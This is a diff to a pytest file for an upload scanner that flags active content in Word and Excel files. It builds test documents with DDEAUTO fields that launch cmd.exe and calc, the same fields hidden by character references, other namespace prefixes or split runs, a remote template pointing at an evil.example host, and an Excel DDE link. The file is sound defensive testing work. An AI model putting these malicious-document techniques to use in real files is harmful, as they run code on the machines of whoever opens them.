@@ -1,52 +1,151 @@
-"""Word field codes are read in time proportional to the document, whatever its bytes."""
+"""Office XML parts are read with an XML parser, in time proportional to the document.
+
+The parser decodes character references and matches elements by namespace, so neither a
+reference, another prefix nor a part outside the usual folder hides a DDE field or a remote
+template; a part with a DTD or entities, or that is not well-formed, fails closed.
+"""
 
 from __future__ import annotations
 
 import io
-import random
-import re
+import os
 import time
 import zipfile
 
 import pytest
 
 from upload_sentinel import UploadSentinel
-from upload_sentinel.validators.active_content import _instr_texts
 
-ORACLE = re.compile(rb"<w:instrText\b[^>]*>(.*?)</w:instrText>", re.DOTALL)
-PIECES = [b"<w:instrText", b"</w:instrText>", b">", b"<", b" ", b"x", b"X", b"_", b"DDE", b"\n",
-          b"<w:instrTextX>", b"</w:instrText", b"w:instrText>"]  # fmt: skip
-
-
-@pytest.mark.parametrize("seed", range(4))
-def test_scan_agrees_with_the_regex(seed):
-    rng = random.Random(seed)  # noqa: S311
-    for _ in range(5000):
-        data = b"".join(rng.choices(PIECES, k=rng.randint(0, 25)))
-        assert _instr_texts(data) == ORACLE.findall(data), data
+ON = UploadSentinel(allowed_extensions=[".docx", ".xlsx"], block_active_content=True)
+W = "http://schemas.openxmlformats.org/wordprocessingml/2006/main"
+RELS = "http://schemas.openxmlformats.org/package/2006/relationships"
+DDE = 'DDEAUTO c:\\\\windows\\\\system32\\\\cmd.exe "/k calc.exe"'
+TYPES = b'<Types xmlns="http://schemas.openxmlformats.org/package/2006/content-types"/>'
 
 
-def docx(document: bytes) -> bytes:
+def document(runs: str, prefix: str = "w") -> bytes:
+    return (
+        f'<?xml version="1.0"?><{prefix}:document xmlns:{prefix}="{W}"><{prefix}:body>'
+        f"<{prefix}:p>{runs}</{prefix}:p></{prefix}:body></{prefix}:document>"
+    ).encode()
+
+
+def package(*parts: tuple[str, bytes]) -> bytes:
     b = io.BytesIO()
     with zipfile.ZipFile(b, "w", zipfile.ZIP_DEFLATED) as z:
-        z.writestr("[Content_Types].xml", "<Types/>")
-        z.writestr("word/document.xml", document)
+        z.writestr("[Content_Types].xml", TYPES)
+        for name, data in parts:
+            z.writestr(name, data)
     return b.getvalue()
 
 
-@pytest.mark.parametrize("unit", [b"<w:instrText x>", b"<w:instrText>", b"<w:instrText "])
-def test_crafted_documents_are_checked_quickly(unit):
-    data = docx(unit * 200_000)
-    sentinel = UploadSentinel(allowed_extensions=[".docx"], block_active_content=True)
-    start = time.perf_counter()
-    sentinel.validate_bytes(data, "a.docx")
-    assert time.perf_counter() - start < 2.0
+def _active(data: bytes, name: str = "a.docx"):
+    result = ON.validate_bytes(data, name)
+    return next(f for f in result.findings if f.check == "active_content")
 
 
-def test_dde_split_across_runs_is_still_found():
-    xml = (
-        b'<w:r><w:instrText xml:space="preserve"> DD</w:instrText></w:r>'
-        b"<w:r><w:instrText>E cmd</w:instrText></w:r>"
+def field(text: str, prefix: str = "w") -> str:
+    return f"<{prefix}:r><{prefix}:instrText>{text}</{prefix}:instrText></{prefix}:r>"
+
+
+def test_plain_dde_field_fails():
+    assert not _active(package(("word/document.xml", document(field(DDE))))).passed
+
+
+def test_character_reference_in_the_field_code_is_decoded():
+    data = package(("word/document.xml", document(field("D&#68;" + DDE[2:]))))
+    assert not _active(data).passed
+
+
+def test_another_prefix_for_the_word_namespace_is_matched():
+    runs = field(DDE, prefix="x")
+    data = package(("word/document.xml", document(runs, prefix="x")))
+    assert not _active(data).passed
+
+
+def test_main_part_outside_the_word_folder_is_read():
+    data = package(("doc/main.xml", document(field(DDE))))
+    assert not _active(data).passed
+
+
+def test_field_split_across_runs_and_references_is_found():
+    runs = field(" DD") + field("&#69;AUTO c:\\x.exe")
+    assert not _active(package(("word/document.xml", document(runs)))).passed
+
+
+def test_simple_field_instr_attribute_with_a_reference_fails():
+    runs = '<w:fldSimple w:instr="&#32;DDE c:\\x.exe"/>'
+    assert not _active(package(("word/document.xml", document(runs)))).passed
+
+
+def remote(mode: str) -> bytes:
+    return (
+        f'<Relationships xmlns="{RELS}"><Relationship Id="rId9" Type="http://schemas.'
+        'openxmlformats.org/officeDocument/2006/relationships/attachedTemplate" '
+        f'Target="https://evil.example/t.dotm" TargetMode="{mode}"/></Relationships>'
+    ).encode()
+
+
+@pytest.mark.parametrize("mode", ["External", "Extern&#97;l"])
+def test_remote_template_fails_however_spelled(mode):
+    data = package(
+        ("word/document.xml", document(field(" PAGE "))),
+        ("word/_rels/settings.xml.rels", remote(mode)),
     )
-    sentinel = UploadSentinel(allowed_extensions=[".docx"], block_active_content=True)
-    assert not sentinel.validate_bytes(docx(xml), "a.docx").passed
+    assert not _active(data).passed
+
+
+def test_excel_dde_link_with_a_namespace_prefix_fails():
+    link = (
+        b'<x:externalLink xmlns:x="http://schemas.openxmlformats.org/spreadsheetml/2006/main">'
+        b'<x:ddeLink ddeService="cmd" ddeTopic="/c calc"/></x:externalLink>'
+    )
+    data = package(("xl/other/link.xml", link))
+    assert not _active(data, "a.xlsx").passed
+
+
+@pytest.mark.parametrize(
+    "body",
+    [
+        b'<?xml version="1.0"?><!DOCTYPE d [<!ENTITY e "x">]><d>&e;</d>',
+        b"<w:document><w:body/></w:document>",  # prefix never declared
+        b"<d><unclosed></d>",
+    ],
+)
+def test_part_that_cannot_be_parsed_fails_closed(body):
+    finding = _active(package(("word/document.xml", body)))
+    assert not finding.passed
+    assert "cannot be read" in finding.message
+
+
+def test_clean_document_passes():
+    runs = field(" MERGEFIELD Hidden ") + field(" PAGE ")
+    assert _active(package(("word/document.xml", document(runs)))).passed
+
+
+def padded(*parts: tuple[str, bytes]) -> bytes:
+    """A package whose compression ratio stays within the default limit, so it is read."""
+    size = sum(len(d) for _, d in parts)
+    return package(*parts, ("pad.bin", os.urandom(size // 50)))
+
+
+def _cpu(data: bytes) -> float:
+    start = time.process_time()
+    ON.validate_bytes(data, "a.docx")
+    return time.process_time() - start
+
+
+@pytest.mark.parametrize(
+    "unit", [b"<w:instrText x>", b"<w:instrText>", b"<w:instrText ", b"<Relationship "]
+)
+def test_crafted_documents_are_checked_quickly(unit):
+    data = padded(("word/document.xml", unit * 200_000))
+    assert _cpu(data) < 2.0
+
+
+def test_many_small_elements_cost_time_in_proportion():
+    # With "instr" in the part every element reaches a Python handler: the worst case.
+    small = padded(("word/document.xml", document(field("x") + "<w:r/>" * 1_000_000)))
+    large = padded(("word/document.xml", document(field("x") + "<w:r/>" * 2_000_000)))
+    assert "archive_bomb" not in {f.check for f in ON.validate_bytes(large, "a.docx").failed_checks}
+    assert _cpu(large) < 3 * max(_cpu(small), 0.05)
